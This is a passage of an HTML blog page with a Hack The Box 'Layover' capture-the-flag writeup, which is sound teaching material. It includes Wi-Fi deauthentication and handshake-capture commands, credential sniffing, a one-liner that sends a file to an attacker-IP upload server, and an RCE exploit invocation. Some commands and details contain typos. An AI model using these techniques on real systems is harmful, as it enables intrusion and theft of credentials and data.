@@ -1,0 +1,166 @@
+<!DOCTYPE html>
+<html lang="en" class="dark scroll-smooth">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>HTB: Layover — Writeup | 0xOGH</title>
+
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet" />
+
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script>
+    tailwind.config = {
+      darkMode: 'class',
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ['Inter', 'sans-serif'],
+            mono: ['JetBrains Mono', 'monospace']
+          }
+        }
+      }
+    };
+  </script>
+
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/styles/atom-one-dark.min.css" />
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+
+  <link rel="stylesheet" href="../assets/css/style.css" />
+</head>
+<body class="antialiased selection:bg-emerald-500/30 selection:text-emerald-200 min-h-screen flex flex-col">
+
+  <!-- Image Lightbox Modal -->
+  <div id="image-lightbox" onclick="closeLightbox()" class="fixed inset-0 z-50 hidden bg-black/90 backdrop-blur-sm flex items-center justify-center p-4 cursor-zoom-out">
+    <img id="lightbox-img" src="" alt="Screenshot" class="max-w-full max-h-[92vh] rounded-xl border border-slate-700 shadow-2xl" />
+  </div>
+
+  <!-- Navigation Header -->
+  <header class="sticky top-0 z-40 border-b border-slate-800/80 bg-[#090d16]/85 backdrop-blur-md">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+      <div class="flex items-center justify-between h-16">
+        <a href="../index.html" class="flex items-center gap-2.5 group">
+          <div class="w-9 h-9 rounded-lg bg-emerald-500/10 border border-emerald-500/30 flex items-center justify-center text-emerald-400 font-mono font-bold group-hover:bg-emerald-500/20 transition">
+            &gt;_
+          </div>
+          <div>
+            <span class="font-mono font-bold text-slate-100 tracking-tight text-base sm:text-lg">0xOGH</span>
+            <span class="hidden md:inline-block text-xs font-mono text-emerald-400 ml-2 px-2 py-0.5 rounded-full bg-emerald-500/10 border border-emerald-500/20">
+              root@0xOGH:~#
+            </span>
+          </div>
+        </a>
+
+        <nav class="hidden md:flex items-center gap-6 text-sm font-medium text-slate-300">
+          <a href="../index.html#skills" class="hover:text-emerald-400 transition">Skills &amp; Arsenal</a>
+          <a href="../writeups.html" class="text-emerald-400 font-semibold transition flex items-center gap-1.5">
+            Writeups
+            <span id="nav-writeup-count" class="text-[11px] font-mono px-1.5 py-0.2 bg-emerald-500/15 text-emerald-400 border border-emerald-500/30 rounded-md">0</span>
+          </a>
+          <a href="../index.html#blog" class="hover:text-cyan-400 transition flex items-center gap-1.5">
+            Blog &amp; Research
+            <span id="nav-blog-count" class="text-[11px] font-mono px-1.5 py-0.2 bg-slate-800 text-cyan-400 rounded-md">0</span>
+          </a>
+          <a href="../index.html#contact" class="hover:text-emerald-400 transition">Contact</a>
+        </nav>
+
+        <button id="mobile-menu-btn" onclick="toggleMobileMenu()" class="md:hidden p-2 rounded-lg text-slate-300 hover:bg-slate-800 border border-slate-800" aria-label="Toggle Menu">
+          <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 6h16M4 12h16M4 18h16"/></svg>
+        </button>
+      </div>
+
+      <div id="mobile-menu" class="hidden md:hidden pb-4 pt-2 border-t border-slate-800/80 space-y-2">
+        <a href="../index.html#skills" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Skills &amp; Arsenal</a>
+        <a href="../writeups.html" class="block px-3 py-2 rounded-lg text-sm text-emerald-400 font-semibold bg-slate-900">CTF &amp; Lab Writeups</a>
+        <a href="../index.html#blog" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Security Blog</a>
+        <a href="../index.html#contact" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Contact &amp; Socials</a>
+      </div>
+    </div>
+  </header>
+
+  <main class="flex-1 py-10 sm:py-14">
+    <div class="max-w-4xl mx-auto px-4 sm:px-6 lg:px-8">
+
+      <div class="mb-6 flex items-center justify-between">
+        <a href="../writeups.html" class="inline-flex items-center gap-2 text-xs font-mono text-slate-400 hover:text-emerald-400 transition">
+          <span>&larr; Back to All Writeups</span>
+        </a>
+        <span class="text-xs font-mono text-slate-500">Click any screenshot to zoom</span>
+      </div>
+
+      <article class="rounded-2xl bg-[#0f172a]/90 border border-slate-800 shadow-2xl overflow-hidden">
+        <div class="px-6 sm:px-10 pt-8 pb-6 border-b border-slate-800/80 bg-slate-900/40">
+          <div class="flex flex-wrap items-center gap-2.5 mb-4">
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono font-semibold bg-lime-500/10 text-lime-400 border border-lime-500/30">
+              Hack The Box
+            </span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono font-semibold bg-slate-800 text-amber-400">
+              ● Medium
+            </span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-cyan-400 border border-slate-800">
+              Linux
+            </span>
+          </div>
+
+          <h1 class="text-2xl sm:text-4xl font-extrabold text-white leading-tight">
+            Layover &ndash; (HackTheBox)
+          </h1>
+
+          <div class="flex flex-wrap items-center gap-3 mt-4 text-xs font-mono text-slate-400">
+            <span>2026-12-05</span>
+            <span>•</span>
+            <span>8 min read</span>
+            <span>•</span>
+            <span>Author: 0xOGH</span>
+          </div>
+
+          <div class="flex flex-wrap gap-2 mt-4">
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#Linux</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#CVE-2026-92592</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#Web-Exploitation</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#PrivEsc</span>
+          </div>
+        </div>
+
+        <div id="article-content" class="px-6 sm:px-10 py-8 markdown-body">
+<figure id="42da9aee-de73-80ed-b532-cffd32fe3857" class="image" data-notion-image="image.png" dir="ltr"><img src="layover/image.png"/></figure><h1 id="42da9aee-de73-80a7-8fac-e150bb52844f" class="" dir="auto">Introduction </h1><h4 id="42da9aee-de73-800f-ac57-cf6877d32b24" class="" dir="auto">In this writeup, I&#x27;ll walk through my approach to solving <strong>Layover</strong> on Hack The Box, covering the enumeration process, identifying potential attack vectors, and exploiting the discovered vulnerabilities to gain initial access and escalate privileges.</h4><h3 id="42da9aee-de73-80dc-8616-d18771823a45" class="" dir="auto">Let&#x27;s get started!</h3><p id="42da9aee-de73-8030-aa3b-dddaa7730a34" class="" dir="auto">The machine comes with credentials provided by Hack The Box. Let&#x27;s start the machine, use the provided credentials when needed, </p><figure id="42da9aee-de73-802f-aeef-fbcebdca4145" class="image" data-notion-image="image%201.png" dir="ltr"><img loading="lazy" src="layover/image-1.png"/></figure><p id="42da9aee-de73-8072-83c6-e0607fd121ed" class="" dir="auto">We begin with an Nmap scan to identify open ports, running services, and their versions, helping us understand the target&#x27;s attack surface and determine our next enumeration steps.</p><pre id="42da9aee-de73-80fe-9daa-d21a56d30894" class="code code-wrap" data-notion-code-syntax="powershell"><code class="language-powershell" style="white-space:pre-wrap;word-break:break-all">nmap -sC -sV -Pn &lt;machine-ip&gt;</code></pre><figure id="42da9aee-de73-80bf-98fd-ead056a0e3ba" class="image" data-notion-image="image%202.png" dir="ltr"><img loading="lazy" src="layover/image-2.png"/></figure><p id="42da9aee-de73-8061-b8a2-ce3e5b115487" class="" dir="auto">The Nmap scan reveals two open ports:<mark class="highlight-gray_background" data-notion-highlight="gray_background"> </mark><mark class="highlight-red" data-notion-highlight="red"><mark class="highlight-gray_background" data-notion-highlight="gray_background"><strong>22 (SSH)</strong></mark></mark> and <mark class="highlight-red" data-notion-highlight="red"><mark class="highlight-gray_background" data-notion-highlight="gray_background"><strong>3389 (RDP)</strong></mark></mark>. Since the machine provides credentials, let&#x27;s try using them to establish an RDP connection and gain access to the target machine.</p><pre id="42da9aee-de73-80c5-b232-d9f3b0af09e8" class="code code-wrap" data-notion-code-syntax="powershell"><code class="language-powershell" style="white-space:pre-wrap;word-break:break-all">xfreerdp3 /v:&lt;machine-ip&gt; /u:user /p:password /cert:ignore</code></pre><figure id="42da9aee-de73-807a-9f39-c6939ec041cf" class="image" data-notion-image="image%203.png" dir="ltr"><img loading="lazy" src="layover/image-3.png"/></figure><p id="42da9aee-de73-80b9-ba57-e3cfd8b93657" class="" dir="auto">We successfully established an RDP connection to the target machine using the provided credentials and gained access to the Windows environment. Now that we have initial access, let&#x27;s explore the machine and continue our enumeration to identify potential attack vectors.</p><figure id="42da9aee-de73-8052-bd89-cf826cb49669" class="image" data-notion-image="image%204.png" dir="ltr"><img loading="lazy" src="layover/image-4.png"/></figure><p id="42da9aee-de73-8033-b4c0-fe999a5ad2c6" class="" dir="auto">I started investigating the available privileges to find a possible path for privilege escalation. To my surprise, running <code>sudo -l</code> revealed that my current user has permission to execute all commands with sudo privileges, which could provide a straightforward path to gaining root access.</p><figure id="42da9aee-de73-806f-8a01-e1728c89b2b7" class="image" data-notion-image="image%205.png" dir="ltr"><img loading="lazy" src="layover/image-5.png"/></figure><p id="42da9aee-de73-8040-8344-c48b885408f4" class="" dir="auto">I used <code>sudo su root</code> to switch to the root account </p><figure id="42da9aee-de73-80f4-925d-e84bccaf5522" class="image" data-notion-image="image%206.png" dir="ltr"><img loading="lazy" src="layover/image-6.png"/></figure><p id="42da9aee-de73-801f-a9d2-df0613546182" class="" dir="auto">I continued exploring the system to look for additional information and potential attack vectors. While inspecting the network interfaces using <code>ifconfig</code>, I noticed an additional network interface (WLAN), which could reveal another network connection worth investigating.</p><figure id="42da9aee-de73-807b-ab91-dbc6a58d0488" class="image" data-notion-image="image%207.png" dir="ltr"><img loading="lazy" src="layover/image-7.png"/></figure><p id="42da9aee-de73-80ed-b176-db9179c4ae15" class="" dir="auto">So I decided to investigate further. I opened Firefox and tried accessing the router&#x27;s web interface. I discovered a website running at <code>wifi.international.htb</code></p><figure id="42da9aee-de73-8086-91e4-faf1500e9f5d" class="image" data-notion-image="image%208.png" dir="ltr"><img loading="lazy" src="layover/image-8.png"/></figure><p id="42da9aee-de73-802a-8786-f621f9e4e68c" class="" dir="auto">I tried accessing the <mark class="highlight-red" data-notion-highlight="red"><mark class="highlight-gray_background" data-notion-highlight="gray_background">portal.international.htb</mark></mark>, but unfortunately, the connection failed, and I couldn&#x27;t reach the page. </p><figure id="42da9aee-de73-8002-a59e-e794a582a52d" class="image" data-notion-image="image%209.png" dir="ltr"><img loading="lazy" src="layover/image-9.png"/></figure><p id="42da9aee-de73-80ca-ae67-f0a8bd493c0a" class="" dir="auto"> I decided to connect to the Wi-Fi network and try accessing it again.</p><figure id="42da9aee-de73-80a2-bf9c-d08cb23e96cb" class="image" data-notion-image="image%2010.png" dir="ltr"><img loading="lazy" src="layover/image-10.png"/></figure><p id="42da9aee-de73-8013-98f3-e855a6f6c9fc" class="" dir="auto">I found a login page, but I didn&#x27;t have any credentials to access it. So, I decided to investigate the router&#x27;s authentication process and try to obtain the credentials using Aircrack-ng tools.</p><figure id="42da9aee-de73-8019-899d-f52aef1328d3" class="image" data-notion-image="image%2011.png" dir="ltr"><img loading="lazy" src="layover/image-11.png"/></figure><p id="42da9aee-de73-80ce-aa20-d1dcc3813d0f" class="" dir="auto">I used <mark class="highlight-red" data-notion-highlight="red"><mark class="highlight-gray_background" data-notion-highlight="gray_background"><strong>Airmon-ng</strong></mark></mark> to enable monitor mode on the wireless interface. This allowed me to monitor wireless traffic and continue investigating the network&#x27;s authentication process.</p><pre id="42da9aee-de73-807a-9169-ed7c25543d80" class="code code-wrap" data-notion-code-syntax="bash"><code class="language-bash" style="white-space:pre-wrap;word-break:break-all">sudo airmon-ng start wlan2</code></pre><figure id="42da9aee-de73-8090-9561-f1bf9f217b23" class="image" data-notion-image="image%2012.png" dir="ltr"><img loading="lazy" src="layover/image-12.png"/></figure><p id="42da9aee-de73-8019-8082-dd7d6ea3432d" class="" dir="auto">After that, I used <mark class="highlight-red" data-notion-highlight="red"><mark class="highlight-gray_background" data-notion-highlight="gray_background"><strong>Airodump-ng</strong></mark></mark> to scan nearby wireless networks, identify access points and connected clients, and capture raw 802.11 packets for further analysis.</p><pre id="42da9aee-de73-80b0-91a4-d7278096d593" class="code code-wrap" data-notion-code-syntax="bash"><code class="language-bash" style="white-space:pre-wrap;word-break:break-all">sudo airodump-ng wlan2mon</code></pre><figure id="42da9aee-de73-80b8-85a7-cad4931227b8" class="image" data-notion-image="image%2013.png" dir="ltr"><img loading="lazy" src="layover/image-13.png"/></figure><p id="42da9aee-de73-80b4-9770-d996c60b443f" class="" dir="auto">During the scan, I identified the BSSID of the router and the BSSID of the target client.</p><figure id="42da9aee-de73-807e-9c94-f0ecc89be9e4" class="image" data-notion-image="image%2014.png" dir="ltr"><img loading="lazy" src="layover/image-14.png"/></figure><p id="42da9aee-de73-803e-916d-f7fe13678115" class="" dir="auto">Next, I planned to run <strong>Aireplay-ng</strong> alongside <strong>Airodump-ng</strong> to trigger a client reauthentication and capture the wireless authentication handshake .</p><pre id="42da9aee-de73-80e1-ad14-f42ae1d7603c" class="code code-wrap" data-notion-code-syntax="bash"><code class="language-bash" style="white-space:pre-wrap;word-break:break-all">sudo airodump -c &lt;channel&gt; --bssid &lt;bssid-router&gt; -w &lt;name-file&gt; wlan2mon</code></pre><figure id="42da9aee-de73-800e-a086-fddeaf004b1b" class="image" data-notion-image="image%2015.png" dir="ltr"><img loading="lazy" src="layover/image-15.png"/></figure><pre id="42da9aee-de73-80e5-bdf6-dbbe5904de5b" class="code code-wrap" data-notion-code-syntax="bash"><code class="language-bash" style="white-space:pre-wrap;word-break:break-all">sudo airoplay-ng --deauth &lt;number-packet&gt; -a &lt;bssid-router&gt; -c &lt;bssid-victim&gt; wlan2mon</code></pre><figure id="42da9aee-de73-8082-96f6-d8d5766de67e" class="image" data-notion-image="image%2016.png" dir="ltr"><img loading="lazy" src="layover/image-16.png"/></figure><p id="42da9aee-de73-8051-aeaa-db473ca08c15" class="" dir="auto">After running both tools, I successfully captured the wireless traffic and saved it to a file named <code>capture-01.cap</code> for further analysis.</p><figure id="42da9aee-de73-80da-a417-f836961ec43d" class="image" data-notion-image="image%2017.png" dir="ltr"><img loading="lazy" src="layover/image-17.png"/></figure><figure id="42da9aee-de73-8039-926e-faf31179f824" class="image" data-notion-image="image%2018.png" dir="ltr"><img loading="lazy" src="layover/image-18.png"/></figure><p id="42da9aee-de73-80d5-ad43-c84a9ecbf68f" class="" dir="auto">Next, I opened the captured file in <strong>Wireshark</strong> and applied a filter for <mark class="highlight-red" data-notion-highlight="red"><mark class="highlight-gray_background" data-notion-highlight="gray_background">HTTP POST requests</mark></mark>. This helped me inspect the captured traffic and identify the HTTP requests sent during the authentication process.</p><figure id="42da9aee-de73-80ac-98d6-ee3cbe3fc4ef" class="image" data-notion-image="image%2019.png" dir="ltr"><img loading="lazy" src="layover/image-19.png"/></figure><p id="42da9aee-de73-8072-8785-cc3732114c2c" class="" dir="auto">After applying the filter, I found an HTTP request containing the login credentials. I used <strong>Follow TCP Stream</strong> in Wireshark to inspect the complete request and retrieve the credentials.</p><div class="img-grid"><div><figure id="42da9aee-de73-8088-8c2d-d6d6d735aeb0" class="image" data-notion-image="image%2020.png" dir="ltr"><img loading="lazy" src="layover/image-20.png"/></figure><p id="42da9aee-de73-80ed-a0d7-da10e7ce9042" class="" dir="auto">
+</p></div><div><figure id="42da9aee-de73-8007-8510-e7a18f7765ab" class="image" data-notion-image="image%2021.png" dir="ltr"><img loading="lazy" src="layover/image-21.png"/></figure></div></div><p id="42da9aee-de73-80b1-99b4-db0102abf5c0" class="" dir="auto">After retrieving the credentials, I used them to log in to the portal and successfully gain access.</p><figure id="42da9aee-de73-8016-9966-f8cc20706598" class="image" data-notion-image="image%2022.png" dir="ltr"><img loading="lazy" src="layover/image-22.png"/></figure><p id="42da9aee-de73-8051-8410-decb0cff10f3" class="" dir="auto">After performing some initial reconnaissance, I couldn&#x27;t find any interesting information to investigate further. So, I decided to enumerate the website&#x27;s directories to look for hidden paths. Since I didn&#x27;t have a suitable tool or wordlist, I downloaded a wordlist from <strong>SecLists</strong> and transferred it to the target machine. Then, I used a  loop to test the entries and discover hidden directories.</p><pre id="42da9aee-de73-80d4-aa7f-ecbb38a92880" class="code code-wrap" data-notion-code-syntax="bash"><code class="language-bash" style="white-space:pre-wrap;word-break:break-all">while read -r dir; do
+  code=$(curl -s -o /dev/null -w &quot;%{http_code}&quot; &quot;http://target.com/$dir&quot;)
+  [ &quot;$code&quot; != &quot;404&quot; ] &amp;&amp; echo &quot;$code - /$dir&quot;
+done &lt; wordlist.txt</code></pre><p id="42da9aee-de73-808e-90d3-dcca4f283b4a" class="" dir="auto">After some time, I discovered an admin page. I decided to try logging in using Jenny&#x27;s credentials, and guess what? I successfully logged in!</p><figure id="42da9aee-de73-806c-9a2b-f1a95f3bccac" class="image" data-notion-image="image%2023.png" dir="ltr"><img loading="lazy" src="layover/image-23.png"/></figure><p id="42da9aee-de73-8025-94e9-ed7fb038d12e" class="" dir="auto">After performing some further reconnaissance, I discovered two interesting potential attack vectors. The first was the application version, which was affected by a known CVE that could potentially lead to Remote Code Execution (RCE).</p><figure id="42da9aee-de73-80a3-bab0-da34cdc5a2bc" class="image" data-notion-image="image%2024.png" dir="ltr"><img loading="lazy" src="layover/image-24.png"/></figure><p id="42da9aee-de73-80f6-874c-cb18f2bc80f1" class="" dir="auto">The second potential attack vector was a database backup file that I discovered during the enumeration process.</p><figure id="42da9aee-de73-803e-b6fb-cfa59335b2a5" class="image" data-notion-image="image%2025.png" dir="ltr"><img loading="lazy" src="layover/image-25.png"/></figure><p id="42da9aee-de73-8076-9a48-f10a6d596489" class="" dir="auto">First, I downloaded the database backup file and transferred it to my machine so I could inspect its contents and look for useful information.</p><pre id="42da9aee-de73-8074-b50b-e1748160c9bb" class="code code-wrap" data-notion-code-syntax="bash"><code class="language-bash" style="white-space:pre-wrap;word-break:break-all">#attacker machine 
+python3 -m venv venv
+source venv/bin/activate
+pip install uploadserver 
+python3 -m uploadserer </code></pre><figure id="42da9aee-de73-80f5-a4a2-f1f1442c11a7" class="image" data-notion-image="image%2026.png" dir="ltr"><img loading="lazy" src="layover/image-26.png"/></figure><pre id="42da9aee-de73-80ef-8656-fb1d4c07781f" class="code code-wrap" data-notion-code-syntax="bash"><code class="language-bash" style="white-space:pre-wrap;word-break:break-all">python3 -c &#x27;import requests;requests.post(&quot;http://&lt;attacker-ip&gt;:&lt;port&gt;/upload&quot;,files={&quot;files&quot;:open(&quot;file_name&quot;,&quot;rb&quot;)})&#x27;</code></pre><figure id="42da9aee-de73-8081-8a01-e7268ebf515a" class="image" data-notion-image="5d9d50c8-7c59-4a10-9fb8-74d5f67b9fd1.png" dir="ltr"><img loading="lazy" src="layover/5d9d50c8-7c59-4a10-9fb8-74d5f67b9fd1.png"/></figure><p id="42da9aee-de73-8021-b671-eb13c6d18f8c" class="" dir="auto">Next, I tested the exploit using a simple <code>id</code> command, and it worked successfully. I received the command output, confirming that I had achieved Remote Code Execution (RCE).Next, I tested the exploit using a simple <code>id</code> command, and it worked successfully. I received the command output, confirming that I had achieved Remote Code Execution (RCE).</p><p id="42da9aee-de73-80f9-8962-e99923f45920" class="" dir="auto"><a href="https://github.com/godylockz/CVE-2026-92592/blob/main/craftcms_rce.py">CVE-2026-92592/craftcms_rce.py at main · godylockz/CVE-2026-92592</a></p><figure id="42da9aee-de73-8027-9a76-dab060cc6268" class="image" data-notion-image="image%2027.png" dir="ltr"><img loading="lazy" src="layover/image-27.png"/></figure><p id="42da9aee-de73-802c-83ff-efc11f738004" class="" dir="auto">After confirming RCE, I attempted to obtain a reverse shell. I started a listener on my machine, executed the reverse shell payload, and successfully received a shell on the target machine through the RDP environment.</p><pre id="42da9aee-de73-80cb-ae82-dc6a62017b06" class="code code-wrap" data-notion-code-syntax="bash"><code class="language-bash" style="white-space:pre-wrap;word-break:break-all">python3 exploit.py -t http://portal.international.htb -u jenny -p &#x27;Fl1ghtDeck2026!&#x27; &quot;Command&quot;</code></pre><p id="42da9aee-de73-8067-be0d-f7b3f1dd2bcd" class="" dir="auto"><strong>Note:</strong> Make sure to use the WLAN interface&#x27;s IP address instead of the machine&#x27;s primary IP address when configuring the reverse shell payload.</p><figure id="42da9aee-de73-80eb-a119-d1c0d5e4579e" class="image" data-notion-image="image%2028.png" dir="ltr"><img loading="lazy" src="layover/image-28.png"/></figure><p id="42da9aee-de73-80ea-8939-d7053a94abe3" class="" dir="auto">After performing further reconnaissance, I discovered an environment variable containing the database secret key. This key was compatible with the database backup file I had previously downloaded, allowing me to decrypt it and retrieve the password hash for the <code>aporter</code> user.</p><div class="img-grid"><div><figure id="42da9aee-de73-8099-8f94-d5a2193a2737" class="image" data-notion-image="image%2029.png" dir="ltr"><img loading="lazy" src="layover/image-29.png"/></figure></div><div><figure id="42da9aee-de73-8093-b1b1-cc94c162044a" class="image" data-notion-image="image%2030.png" dir="ltr"><img loading="lazy" src="layover/image-30.png"/></figure></div></div><p id="42da9aee-de73-804a-a7c7-d346b983f5c7" class="" dir="auto">The application uses the Yii encryption framework, and I found an autoload file containing a decryption function. I used this function in a PHP script, along with the database secret key, to decrypt the password hash associated with the <code>aporter</code> user.</p><pre id="42da9aee-de73-805e-ab8d-c0aaacf594cc" class="code code-wrap" data-notion-code-syntax="php"><code class="language-php" style="white-space:pre-wrap;word-break:break-all">php -r &#x27;
+require &quot;/var/www/portal/vendor/autoload.php&quot;;
+$s = new yii\base\Security();
+$key = &quot;IGckihiFK64_lrSgJJ6QLkiPz-ow13Lr&quot;;
+$blob = &quot;u0E7OgbBeWhhPn1HajsFMDg0ZDJhNzUwZTUyNGMxYjBlZDk0MGFkZWE5MmEyMzc0ZjhmMmM4OGNiNTRiNDAzZTA2YWFjM2U5OWU2YWIzMGUPrGNmIwqUOPL3Y0gahxRF5wvwsBHdA3Pf4+d1XnQ4I3W/cqDF7Pr/58qVfPoNl5w=&quot;;
+echo $s-&gt;decryptByKey(base64_decode($blob), $key), &quot;\n&quot;;
+&#x27;</code></pre><figure id="42da9aee-de73-8083-99a7-d2f09b038c46" class="image" data-notion-image="image%2031.png" dir="ltr"><img loading="lazy" src="layover/image-31.png"/></figure><p id="42da9aee-de73-80b8-97dc-d602abfc43d4" class="" dir="auto">After successfully retrieving the password, I used the <code>aporter</code> credentials to log in to the target machine through SSH and retrieve the user flag.</p><figure id="42da9aee-de73-80f7-b0fe-dbe350a4dcd7" class="image" data-notion-image="image%2032.png" dir="ltr"><img loading="lazy" src="layover/image-32.png"/></figure><p id="42da9aee-de73-809c-a42a-ca3b3342fcf9" class="" dir="auto">After running <strong>LinPEAS</strong>, I discovered a custom service running on port <code>613</code>, identified as <strong>CUPS</strong>. After investigating its version, I found that it was affected by a known CVE that could potentially lead to local privilege escalation (LPE).</p><p id="42da9aee-de73-807a-9378-cf262053ba70" class="" dir="auto"><a href="https://github.com/0xc4rc3l/cve-2026-34990-poc">https://github.com/0xc4rc3l/cve-2026-34990-poc</a></p><p id="42da9aee-de73-800b-96bb-d99668abad2d" class="" dir="auto">After transferring the PoC to the target machine and executing it, I successfully exploited the vulnerability and gained root access, completing the privilege escalation.</p><figure id="42da9aee-de73-8096-b2fd-f9ebe4ba5fd6" class="image" data-notion-image="image%2033.png" dir="ltr"><img loading="lazy" src="layover/image-33.png"/></figure><p id="42da9aee-de73-80b3-ac8a-e2ff08b01624" class="" dir="auto">With root access, I was finally able to retrieve the root flag and complete the <mark class="highlight-red" data-notion-highlight="red"><mark class="highlight-gray_background" data-notion-highlight="gray_background"><strong>Layover</strong></mark></mark><mark class="highlight-red" data-notion-highlight="red"><mark class="highlight-gray_background" data-notion-highlight="gray_background"> </mark></mark>machine!</p><figure id="42da9aee-de73-8005-a73e-c4e4028b703a" class="image" data-notion-image="image%2034.png" dir="ltr"><img loading="lazy" src="layover/image-34.png"/></figure><figure id="42da9aee-de73-8031-81ec-c44298d2aadf" class="image" data-notion-image="download.gif" dir="ltr"><img loading="lazy" src="layover/download.gif"/></figure><p id="42da9aee-de73-8002-b1d6-f2d694b07353" class="" dir="auto">If you have any feedback or suggestions, feel free to share them in the comments. I hope you learned something new from this walkthrough. Thanks for reading, and see you in the next machine!</p>
+        </div>
+      </article>
+
+      <div class="mt-8 flex items-center justify-between">
+        <a href="../writeups.html" class="px-4 py-2.5 rounded-xl text-xs font-mono bg-slate-900 border border-slate-800 text-slate-300 hover:border-emerald-500/50 hover:text-emerald-400 transition">
+          &larr; All Writeups
+        </a>
+        <a href="#top" onclick="window.scrollTo({top:0,behavior:'smooth'});return false;" class="px-4 py-2.5 rounded-xl text-xs font-mono bg-slate-900 border border-slate-800 text-slate-300 hover:border-cyan-500/50 hover:text-cyan-400 transition">
+          &uarr; Back to Top
+        </a>
+      </div>
+    </div>
+  </main>
+
+  <footer class="border-t border-slate-800/80 py-8 bg-[#070a11]">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 flex flex-col sm:flex-row items-center justify-between gap-4 text-xs text-slate-500 font-mono">
+      <div>&copy; <span id="year"></span> 0xOGH. Built for Offensive Security &amp; Research.</div>
+      <a href="../writeups.html" class="hover:text-emerald-400 transition">Writeups Archive</a>
+    </div>
+  </footer>
+
+  <script src="../assets/js/data.js"></script>
+  <script src="../assets/js/main.js"></script>
+</body>
+</html>
